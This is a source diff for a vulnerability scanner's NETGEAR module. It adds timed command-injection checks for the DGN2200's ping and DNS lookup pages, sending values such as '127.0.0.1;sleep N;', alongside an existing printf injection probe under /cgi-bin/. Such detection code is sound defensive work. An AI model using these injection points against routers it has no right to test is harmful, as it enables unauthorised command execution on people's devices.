@@ -20,6 +20,8 @@ const (
 	ruleNetgearCGI   = "app.netgear.cve-2016-6277"
 	ruleNetgearBoard = "app.netgear.cve-2016-1555"
 	ruleNetgearAdmin = "app.netgear.cve-2017-5521"
+	ruleNetgearPing  = "app.netgear.cve-2017-6077"
+	ruleNetgearDNS   = "app.netgear.cve-2017-6334"
 )
 
 var (
@@ -30,7 +32,9 @@ var (
 	// netgearRecovered the password recovery's last page.
 	netgearID        = regexp.MustCompile(`unauth\.cgi\?id=(\d+)`)
 	netgearRecovered = regexp.MustCompile(`(?is)Router Admin Password\s*</td>\s*<td[^>]*>\s*[^<\s]`)
-	netgearTitle     = regexp.MustCompile(`(?i)<title>\s*NETGEAR[^<]*</title>`)
+	// netgearDGN is the DGN2200's first page, signed in.
+	netgearDGN   = regexp.MustCompile(`(?i)<META name="description" content="DGN2200`)
+	netgearTitle = regexp.MustCompile(`(?i)<title>\s*NETGEAR[^<]*</title>`)
 )
 
 // netgearPrintf starts the probe of CVE-2016-6277. The command's output is
@@ -58,30 +62,38 @@ const netgearPrintf = `/cgi-bin/;printf${IFS}HTTP\\0571.0\\040200\\040OK\\n\\n`
 //     number that a refused sign-in gives, without the questions before it.
 //     The password isn't kept. Where the owner has turned recovery on, the
 //     page asks the questions, and nothing is reported.
+//   - CVE-2017-6077 and CVE-2017-6334 (DGN2200), when the scan is signed in
+//     (its headers have the router's account): the diagnostics page's ping
+//     and DNS lookup put the address and the name in a command. Timed.
 //
-// Validated on the R7000 1.0.7.2, the WNAP320 2.0.3 and 3.0.5.0 (fixed),
+// Validated on the DGN2200 1.0.0.50, the R7000 1.0.7.2, the WNAP320 2.0.3 and 3.0.5.0 (fixed),
 // and the R8500 1.0.2.26 and 1.0.2.100 (fixed) in test/labs/firmware.
 type Netgear struct{}
 
 func (Netgear) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.netgear",
-		Name: "NETGEAR router and access point command injection and password disclosure (CVE-2016-6277, CVE-2016-1555, CVE-2017-5521)",
+		Name: "NETGEAR router and access point command injection and password disclosure (CVE-2016-6277, CVE-2016-1555, CVE-2017-5521, CVE-2017-6077, CVE-2017-6334)",
 		Description: "On NETGEAR routers, has a command after /cgi-bin/; print the sum of two random numbers. On its " +
 			"access points, puts a sleep in the factory page's macAddress, timed, in a value that writes nothing to the device. " +
-			"Asks routers for the last page of the password recovery, with the number a refused sign-in gives.",
+			"Asks routers for the last page of the password recovery, with the number a refused sign-in gives. " +
+			"Signed in to a DGN2200, puts a sleep in the diagnostics page's ping and DNS lookup, timed.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "netgear", "device", "cmdi", "rce"},
-		Rules:         []string{ruleNetgearCGI, ruleNetgearBoard, ruleNetgearAdmin},
+		Rules:         []string{ruleNetgearCGI, ruleNetgearBoard, ruleNetgearAdmin, ruleNetgearPing, ruleNetgearDNS},
 	}
 }
 
 func (Netgear) Run(ctx context.Context, env *engine.Env) error {
 	model, router := pageHeader(env, "WWW-Authenticate", netgearRealm)
-	titled := false
+	titled, dgn := false, false
 	for _, ex := range pages(env) {
+		dgn = dgn || netgearDGN.Match(ex.Body)
 		titled = titled || (isHTML(ex) && netgearTitle.Match(ex.Body))
+	}
+	if dgn {
+		netgearDiagnostics(ctx, env)
 	}
 	if !router && !titled {
 		return nil
@@ -131,6 +143,30 @@ func netgearCGI(ctx context.Context, env *engine.Env, model string) {
 	env.Emit(finding.Finding{RuleID: ruleNetgearCGI, Confidence: finding.ConfidenceCertain,
 		Location: finding.Location{URL: env.Target.ResolveReference(&url.URL{Path: "/cgi-bin/"}).String(), Method: http.MethodGet,
 			Parameter: "path", ParameterIn: "path"}, Evidence: *ev})
+}
+
+// netgearDiagnostics tests the DGN2200's diagnostics page: its ping of an
+// address, and its lookup of a name, both the router's own.
+func netgearDiagnostics(ctx context.Context, env *engine.Env) {
+	for _, d := range []struct{ rule, page, param, value, what, button string }{
+		{ruleNetgearPing, "/ping.cgi", "ping_IPAddr", "127.0.0.1", "the address to ping", "ping"},
+		{ruleNetgearDNS, "/dnslookup.cgi", "host_name", "localhost", "the name to look up", "lookup"},
+	} {
+		value := func(secs int) string { return d.value + ";sleep " + strconv.Itoa(secs) + ";" }
+		res, ex := sleptFor(ctx, env, func(ctx context.Context, secs int) (*http.Request, error) {
+			req, err := rawRequest(ctx, env, http.MethodPost, d.page, url.Values{d.param: {value(secs)}, d.button: {"yes"}}.Encode())
+			if err == nil {
+				req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+			}
+			return req, err
+		})
+		if res == nil {
+			continue
+		}
+		emitSlept(env, d.rule, d.what, value(res.Seconds),
+			finding.Location{URL: env.Target.ResolveReference(&url.URL{Path: d.page}).String(), Method: http.MethodPost,
+				Parameter: d.param, ParameterIn: "body"}, res, ex, map[string]string{"model": "NETGEAR DGN2200"})
+	}
 }
 
 func netgearPassword(ctx context.Context, env *engine.Env) {
